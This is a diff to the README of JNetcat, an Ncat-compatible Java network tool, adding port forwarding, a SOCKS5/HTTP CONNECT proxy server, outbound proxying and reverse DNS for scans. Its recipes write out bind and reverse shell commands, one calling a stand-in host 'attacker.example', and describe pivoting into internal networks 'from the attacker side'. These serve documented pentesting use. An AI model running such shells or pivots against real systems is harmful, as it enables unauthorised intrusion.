@@ -2,7 +2,7 @@
 
 [![verify](https://github.com/io-panic/desktop-jnetcat/actions/workflows/verify.yml/badge.svg)](https://github.com/io-panic/desktop-jnetcat/actions/workflows/verify.yml)
 
-> A network debugging tool (TCP/UDP client, server and port scanner, with an nmap-style scan subset),
+> A network debugging and pivoting tool (TCP/UDP client, server, port scanner, forwarder and proxy),
 > **Ncat compatible**, with a bundled minimal JRE.
 
 ```
@@ -10,6 +10,8 @@ jnc [options] [host] [port]      connect as a client (-z: port scan, ranges and 
 jnc -l [options] <port>          listen as a server
 jnc --jn-http [options] [port]   serve the current directory over HTTP (static files)
 jnc --jn-nmap [options] <target> nmap-style scan: CIDR/ranges, top ports, service detection, reports
+jnc --jn-forward <local>=<host>:<port>   TCP port forwarding / pivot relay
+jnc --jn-proxy-server [options] <port>   SOCKS5 + HTTP CONNECT proxy server
 ```
 
 ## Requirements
@@ -41,6 +43,11 @@ jnc -zv 192.168.1.10 20-30 80 443       TCP port scan, open ports reported, exit
 jnc --jn-nmap 192.168.1.0/24 --jn-top-ports 100    nmap-style scan of a whole subnet
 jnc --jn-service 127.0.0.1 --jn-ports 22,80,8000-8010   banner/version detection on chosen ports
 jnc --jn-nmap 10.0.0.1-20 --jn-ports 1-1024 --jn-report scan.json   scan + JSON report
+jnc --jn-nmap --jn-reverse-dns 10.0.0.0/24      add PTR names (address / ptr) to the report
+
+jnc --jn-forward 127.0.0.1:8080=10.0.0.5:80     pivot: relay local port 8080 to 10.0.0.5:80
+jnc --jn-proxy-server 1080 --jn-bind 127.0.0.1  SOCKS5 + HTTP CONNECT proxy (proxychains, curl, browser)
+jnc --proxy corp:8080 --proxy-type socks5 target 443    client through an outbound proxy
 jnc -p 31337 -s 10.1.2.3 example.com 42 source port and source address
 jnc -u -i 800ms host 53                 UDP client with an 800 ms idle timeout
 
@@ -96,6 +103,9 @@ jnc --jn-http --ssl --ssl-cert server.crt --ssl-key server.key 8443   serve the 
 | `--ssl-ciphers <list>` | comma separated TLS cipher suite names (JDK names, e.g. `TLS_AES_256_GCM_SHA384`) |
 | `--ssl-servername <name>` | SNI server name, also used for host name verification |
 | `--ssl-alpn <list>` | comma separated ALPN protocols (e.g. `h2,http/1.1`) |
+| `--proxy <host:port>` | connect through an HTTP CONNECT or SOCKS5 proxy (client and scan modes) |
+| `--proxy-type <type>` | proxy protocol: `http` (default) or `socks5` (`socks4` is rejected) |
+| `--proxy-auth <user:pass>` | credentials for `--proxy` or for the `--jn-proxy-server` listener |
 | `-z` | zero-I/O scan: report open ports only (TCP connect; UDP datagram sent; `-z --ssl` tests the TLS handshake; `--jn-nmap` switches to the nmap-style output) |
 | `-v`, `--verbose` | increase log verbosity (repeatable: `-v` debug, `-vv` trace) |
 | `-h`, `--help` | show help |
@@ -129,6 +139,9 @@ Options can be grouped (`-zv`, `-lkv`) and values attached (`-w5`, `-p8080`) or 
 | `--jn-exclude <list>` | nmap mode: excluded targets (host, range, CIDR, comma list) |
 | `--jn-report <file>` | scan: write a report (`text`, JSON or CSV, default from the extension) |
 | `--jn-report-format <f>` | report format: `text`, `json` or `csv` |
+| `--jn-reverse-dns` | with `--jn-nmap`: resolve PTR names for scanned addresses (text/JSON/CSV reports) |
+| `--jn-forward <local>=<host>:<port>` | TCP port relay (repeatable): `[addr:]port=host:port`, multi-client |
+| `--jn-proxy-server <port>` | serve SOCKS5 (CONNECT) and HTTP CONNECT on one port (multi-client, `--ssl` listener) |
 
 ## Output formats (`--jn-format`)
 
@@ -213,7 +226,9 @@ Targets: host names, IPv4 literals, comma separated lists, last-octet ranges (`1
 IPv4 CIDR (`10.0.0.0/24`, host bits are masked). IPv6 is accepted as a literal address only.
 Expansion is capped at 65536 addresses; unresolved hosts are reported on stderr and the scan
 continues with the other targets. `--jn-exclude` uses the same syntax but is compiled into ranges,
-so `--jn-exclude 10.0.0.0/8` is instant.
+so `--jn-exclude 10.0.0.0/8` is instant. `--jn-reverse-dns` (nmap mode only, incompatible with
+`-n/--nodns`) resolves PTR names concurrently before scanning, with a 1 s total budget and
+fail-open behaviour; unresolved addresses are simply reported without a name.
 
 Ports: `--jn-ports` accepts ports, `low-high` ranges and service names from the built-in table
 (`ssh`, `http`, `https`, `redis`...); `--jn-top-ports N` scans the N most common ports of that table
@@ -269,6 +284,8 @@ scanned port; JSON is hand written and properly escaped:
   "hosts": [
     {
       "host": "127.0.0.1",
+      "address": "127.0.0.1",
+      "hostnames": ["localhost"],
       "latencyMs": 1,
       "ports": [
         {
@@ -287,15 +304,93 @@ scanned port; JSON is hand written and properly escaped:
 }
 ```
 
-CSV header: `host,port,protocol,state,latencyMs,service,product,version,banner,tls` (empty fields
-when unknown, RFC 4180 quoting). Exit code: `0` when at least one port is open, `1` otherwise.
+CSV header: `host,port,protocol,state,latencyMs,service,product,version,banner,tls,address,ptr`
+(empty fields when unknown, RFC 4180 quoting; `address` is always filled in real scans, `ptr` only
+with `--jn-reverse-dns`). The text header becomes `Scan report for <ptr> (<address>)` when a PTR was
+resolved, or `<label> (<address>)` when the resolved address differs from the label.
+Exit code: `0` when at least one port is open, `1` otherwise.
 
 Not supported (by design): SYN/FIN/Xmas/NULL scans, OS detection, NSE scripts, spoofing/decoys, raw
 sockets; Nmap's `nmap-services` and `nmap-service-probes` databases are not bundled (NPSL licence) —
 the port table and the banner rules are JNetcat's own. UDP keeps the `-z -u` caveat (a datagram is
 sent, no ICMP-based state). `--ssl` forces a TLS handshake on every scanned port; combined with
-`--jn-service` the service is reported as `ssl`. No reverse DNS: hosts are reported as given or as
-expanded addresses.
+`--jn-service` the service is reported as `ssl`. Without `--jn-reverse-dns`, hosts are reported as
+given or as expanded addresses.
+
+## Pivoting: port forwarding and proxy
+
+### TCP port forwarding (`--jn-forward`)
+
+`jnc --jn-forward [addr:]port=host:port` listens locally and relays every client to a fixed target
+(the classic socat/relay pivot). The option is repeatable, multi-client by default, and `=` keeps the
+syntax safe on Windows shells:
+
+```
+jnc --jn-forward 127.0.0.1:8080=10.0.0.5:80          local forward on the pivot or on your machine
+jnc --jn-forward 8080=localhost:9000                 bind all interfaces, relay to localhost:9000
+jnc --jn-bind 127.0.0.1 --allow 10.8.0.0/24 --jn-forward 8080=10.0.0.5:80 --jn-forward 8443=10.0.0.6:443
+jnc --jn-forward '[::1]:8080=[::1]:80'               IPv6 literals are bracketed
+```
+
+* Each listener has its own target (`host:port`, resolved at startup; unresolved targets fail the
+  bind with an explicit error). Listen addresses default to all interfaces unless the spec has an
+  address or `--jn-bind` is given.
+* Multi-client: one virtual thread per client, bounded by `-m` (default 100), `-w` for the target
+  connect timeout, `-i` idle timeout closes a quiet session (both sockets), `-s` binds the source
+  address of outgoing connections, `--allow/--deny` filters clients, `-I/-O` socket buffers apply.
+* Half-close is propagated (`shutdownOutput` on EOF both ways), so request/response protocols that
+  end with EOF work; relay events (`Forward 8080 -> 10.0.0.5:80 from 10.8.0.3`, byte counters) go to
+  stderr, stdout stays empty.
+* Forward mode is plain TCP only: `--ssl`, `-e/-c`, `-o/-x`, `-p`, UDP and positional arguments are
+  rejected with explicit errors. TLS still works end-to-end through the tunnel (a browser/tool talking
+  HTTPS to the local port ends up talking to the internal HTTPS service).
+
+### Proxy server (`--jn-proxy-server`)
+
+`jnc --jn-proxy-server 1080` serves **SOCKS5 (CONNECT only) and HTTP CONNECT on the same port**: a
+first byte of `0x05` selects SOCKS5, anything else is parsed as HTTP. One listener is enough to give
+every tool on your side access to the whole internal network:
+
+```
+jnc --jn-proxy-server 1080 --jn-bind 127.0.0.1
+jnc --jn-proxy-server 1080 --proxy-auth user:pass --allow 10.8.0.0/24
+jnc --jn-proxy-server 8443 --ssl --ssl-cert s.crt --ssl-key s.key --proxy-auth user:pass
+# from the attacker side:
+curl --socks5-hostname 127.0.0.1:1080 http://10.0.0.5/          # proxychains4 uses SOCKS5 too
+curl -x http://127.0.0.1:1080 https://10.0.0.5/                 # HTTP CONNECT tunnel
+```
+
+* SOCKS5: RFC 1928 greeting, user/password authentication (RFC 1929) when `--proxy-auth` is set,
+  `CONNECT` with IPv4, domain name (resolved by the proxy, `-n` respected) or IPv6; `BIND` and
+  `UDP ASSOCIATE` are refused with `0x07` (`command not supported`). Replies map connection failures
+  to the standard codes (`0x05` refused, `0x04` host unreachable, `0x06` timeout, ...).
+* HTTP: only `CONNECT host:port HTTP/1.x` is supported (`200 Connection Established`); other methods
+  get `405` with `Allow: CONNECT`. `Proxy-Authorization: Basic` is checked when `--proxy-auth` is set
+  (`407` + `Proxy-Authenticate` otherwise); target failures answer `502`, timeouts `504`.
+* Reuses the listening-mode options: `-m` (default 100 concurrent clients), `-w` negotiation/connect
+  timeout, `-i` idle timeout, `--allow/--deny`, `-s` source address, `-I/-O` buffers, `--ssl` with
+  `--ssl-cert`/`--ssl-key` for a TLS listener. Events are logged on stderr (`Proxy SOCKS5 CONNECT
+  ... from ...`, byte counters); stdout stays empty.
+* Only TCP tunnels: no UDP relay, no plain HTTP proxy requests (`GET http://...`).
+
+### Outbound proxy (`--proxy`)
+
+Client and scan connections can go through an HTTP CONNECT or SOCKS5 proxy (Ncat-compatible flags):
+
+```
+jnc --proxy corp-proxy:8080 --proxy-type http --proxy-auth user:pass target 443
+jnc --proxy 127.0.0.1:1080 --proxy-type socks5 target 22          # e.g. through your own --jn-proxy-server
+jnc --proxy 127.0.0.1:1080 --proxy-type socks5 --jn-nmap 10.0.0.5 --jn-ports 22,80,443
+```
+
+`--proxy-type` defaults to `http`; SOCKS4 is rejected. `--ssl` is applied after the tunnel is
+established, so TLS-over-proxy works. In scan mode every port is scanned through the proxy
+(tunnel failures are reported as `failed`, negotiation timeouts as `timed out`); `-z -u` with a proxy
+is rejected. `--proxy` is not valid in listen, forward or proxy-server modes.
+
+> **Security**: a proxy or forwarder listens like any other netcat listener. Keep it local with
+> `--jn-bind 127.0.0.1`, restrict clients with `--allow`, and enable `--proxy-auth` (and `--ssl` on
+> untrusted networks) before exposing it.
 
 ## TLS
 
@@ -373,9 +468,11 @@ Other accepted fields: `exec`, `shExec`, `quotesFile`, `httpRoot`, `sourceAddres
 `receiveBufferSize`, `sendBufferSize`, `broadcast`, `ssl`, `sslCert`, `sslKey`, `sslTrustfile`, `sslVerify`,
 `sslCiphers`, `sslServername`, `sslAlpn`, `sendFile`, `receiveFile`, `timestamp`, `sslInfo`, `scanThreads`,
 `receiveLimit`, `nmap`, `service`, `topPorts`, `scanProfile`, `targets`, `targetFile`, `exclude`, `reportFile`,
-`reportFormat`.
-Lists (`ports`, `allow`, `deny`, `sslCiphers`, `sslAlpn`, `targets`, `exclude`) are comma separated
-(`ports=80, 8000-8002, ssh`); `ports` accepts service names like `--jn-ports`.
+`reportFormat`, `reverseDns`, `forward`, `proxy`, `proxyType`, `proxyAuth`.
+Lists (`ports`, `allow`, `deny`, `sslCiphers`, `sslAlpn`, `targets`, `exclude`, `forward`) are comma separated
+(`ports=80, 8000-8002, ssh`); `ports` accepts service names like `--jn-ports`, `forward` takes
+`--jn-forward` specs (`forward=127.0.0.1:8080=10.0.0.5:80,8443=10.0.0.6:443`, implies `mode=forward` when
+no mode is set), `proxy=host:port`, `proxyType=http|socks5`, `proxyAuth=user:pass`.
 Enum values are case insensitive; an unknown field, a blank value or an invalid value is a configuration error.
 
 ```
@@ -397,7 +494,8 @@ jnc -f conf/options.properties -w 2 127.0.0.1 10081     # CLI overrides the prof
 | Grouped flags (`-zv`) and attached values (`-w5`) | identical |
 | `-p <port>` together with `-l` | accepted as listen port (GNU/busybox-style convenience) |
 | `-W <bytes>` | ⚠️ TCP client only, counts **bytes** (OpenBSD `-W` counts network packets) |
-| `--jn-send`, `--jn-receive`, `--jn-timestamp`, `--jn-tls-info`, `--jn-scan-threads`, `--jn-http`, `--jn-root`, `--jn-nmap`, `--jn-service`, `--jn-ports`, `--jn-top-ports`, `--jn-scan-profile`, `--jn-target-file`, `--jn-exclude`, `--jn-report`, `--jn-report-format` | ✅ JNetcat extensions (no Ncat equivalent) |
+| `--jn-send`, `--jn-receive`, `--jn-timestamp`, `--jn-tls-info`, `--jn-scan-threads`, `--jn-http`, `--jn-root`, `--jn-nmap`, `--jn-service`, `--jn-ports`, `--jn-top-ports`, `--jn-scan-profile`, `--jn-target-file`, `--jn-exclude`, `--jn-report`, `--jn-report-format`, `--jn-reverse-dns`, `--jn-forward`, `--jn-proxy-server` | ✅ JNetcat extensions (no Ncat equivalent) |
+| `--proxy <host:port>`, `--proxy-type http\|socks5`, `--proxy-auth <user:pass>` | ✅ HTTP CONNECT and SOCKS5 outbound (client and scan); ⚠️ `--proxy-type socks4` is rejected |
 | `-N` | accepted, no-op (already the default) |
 | `-b` | GNU netcat flag: UDP broadcast (not an Ncat option) |
 | UDP scan (`-z -u`) | ⚠️ reports success unless sending failed (same caveat as `nc -uz`) |
@@ -407,7 +505,7 @@ jnc -f conf/options.properties -w 2 127.0.0.1 10081     # CLI overrides the prof
 | TLS: `--ssl`, `--ssl-cert/key/trustfile`, `--ssl-verify/--ssl-noverify`, `--ssl-ciphers`, `--ssl-servername` | ✅ JDK TLS 1.2/1.3; ⚠️ `--ssl-ciphers` takes JDK cipher suite names (not OpenSSL syntax), private key must be PKCS#8 PEM, TCP only |
 | `--ssl-alpn` | ✅ JNetcat extension: comma separated ALPN protocols (`h2,http/1.1`) |
 | `-t/--telnet`, `-U/--unixsock`, `--sctp` | ❌ not supported (explicit error message) |
-| `--proxy*`, `-g/-G`, `-M/-T`, `--broker`, `--chat`, `--lua-exec` | ❌ not supported |
+| `-g/-G`, `-M/-T`, `--broker`, `--chat`, `--lua-exec` | ❌ not supported |
 
 ## Recipes
 
@@ -436,6 +534,26 @@ jnc --jn-nmap --jn-ports ssh,http,https,8080-8090 --jn-scan-profile T4 --jn-excl
 
 # Fast top-100 scan of one host, nmap-like console output
 jnc --jn-nmap 127.0.0.1
+
+# Shells (the classic netcat tricks still work; only use them on systems you are allowed to test)
+jnc -l -k -e cmd.exe 4444                 bind shell on Windows (listener runs the command per client)
+jnc -l -k -c "/bin/sh -i" 4444            bind shell on Unix
+jnc attacker.example 4444 -e cmd.exe      reverse shell: the target connects out to your listener
+jnc -l -k --ssl --ssl-cert s.crt --ssl-key s.key 4444   encrypted bind shell listener
+
+# Pivot: relay a single internal port, then use it locally
+jnc --jn-forward 127.0.0.1:8080=10.0.0.5:80
+curl http://127.0.0.1:8080/               # reaches 10.0.0.5:80 through the pivot
+
+# Pivot: one SOCKS5 + HTTP CONNECT proxy for every tool (proxychains, curl, browser)
+jnc --jn-proxy-server 1080 --jn-bind 127.0.0.1 --proxy-auth user:pass
+
+# Use a proxy for a client connection or a scan (e.g. your own proxy server)
+jnc --proxy 127.0.0.1:1080 --proxy-type socks5 target 22
+jnc --proxy 127.0.0.1:1080 --proxy-type socks5 --jn-nmap 10.0.0.0/24 --jn-top-ports 50
+
+# Reverse DNS in the scan report (PTR names, 1 s budget)
+jnc --jn-nmap --jn-reverse-dns --jn-top-ports 50 10.0.0.0/24 --jn-report scan.json
 
 # Inspect a TLS endpoint (protocol, cipher, ALPN, peer certificate)
 jnc --ssl --jn-tls-info -i 2s example.com 443
@@ -486,6 +604,11 @@ The `jlink` runtime is platform specific (building on Windows produces a Windows
 * Static HTTP server (`--jn-http`): one request per connection (`Connection: close`), `GET`/`HEAD` only,
   no keep-alive, no Range, no POST/PUT, no authentication. The whole root directory is served, dotfiles
   included; bind to `127.0.0.1` or use `--allow` on untrusted networks. The output sink is not written to.
+* Port forwarding (`--jn-forward`): plain TCP only (no TLS on the tunnel legs, no UDP), targets resolved
+  at startup, nothing written to stdout, `-m` limits concurrent clients (default 100).
+* Proxy (`--jn-proxy-server`): TCP CONNECT tunnels only — SOCKS5 `BIND`/`UDP ASSOCIATE` and HTTP proxy
+  requests other than `CONNECT` are refused; no upstream chaining inside the server (`--proxy` is for
+  clients and scans); authentication is SOCKS5 user/password or HTTP Basic, there is no PKI client auth.
 * Port scan (`-z`, `--jn-nmap`): see "Port scanning (nmap-style subset)". TCP connect only (no SYN scan,
   no OS detection, no NSE), target expansion capped at 65536 addresses, hosts scanned sequentially with
   their ports in parallel, `-z -u` still reports success unless sending failed, service probes are
@@ -500,15 +623,23 @@ src/main/java/com/ioleak/jnetcat/
 ├── SelfTest.java         build-time self-test run inside the bundled jlink runtime
 ├── cli/                  CliParser (Ncat options), CliOptions, Help
 ├── config/               RunConfig (immutable, validated), profile loader, enums
-├── core/                 NetworkTool, tcp/, udp/, http/ (static web server), scan/ (port scan, nmap
-│                         subset, service probes, report/ writers), process/ (-e/-c), handler/
+├── core/                 NetworkTool, SocketPump; tcp/, udp/, http/ (static web server),
+│                         scan/ (port scan, nmap subset, service probes, report/ writers),
+│                         forward/ (TCP relay), proxy/ (SOCKS5 + HTTP CONNECT server, outbound
+│                         ProxyConnector), process/ (-e/-c), handler/
 ├── format/               OutputSink: raw, hex, silent, file dumps; ReportFormat
-└── util/                 DurationParser, PortRanges, PortServices, TargetSpecs, AddressResolver, Io
+└── util/                 DurationParser, PortRanges, PortServices, TargetSpecs, HostPort, ReverseDns,
+                          AddressResolver, Io
 src/main/dist/            files copied as-is to target/dist (jnc.bat, conf/)
 ```
 
 ## History
 
+* `v2.3.0` — pivoting pack: `--jn-forward <local>=<host>:<port>` TCP relay (multi-client, `--allow/--deny`,
+  `-m/-w/-i/-s`), `--jn-proxy-server <port>` serving SOCKS5 `CONNECT` and HTTP `CONNECT` on one port
+  (`--proxy-auth`, TLS listener with `--ssl`), `--proxy`/`--proxy-type`/`--proxy-auth` outbound proxy for
+  client and scan modes (Ncat-compatible), `--jn-reverse-dns` PTR lookups in nmap reports
+  (`address`/`ptr` in text, JSON and CSV), still zero dependency outside `java.base`.
 * `v2.2.0` — nmap-style scan subset: `--jn-nmap` with multi-target expansion (comma lists, last-octet
   ranges, IPv4 CIDR, `--jn-target-file`, `--jn-exclude`), `--jn-ports` (comma lists and service names),
   `--jn-top-ports` from a built-in ranked table, virtual-thread scan engine with `--jn-scan-profile`
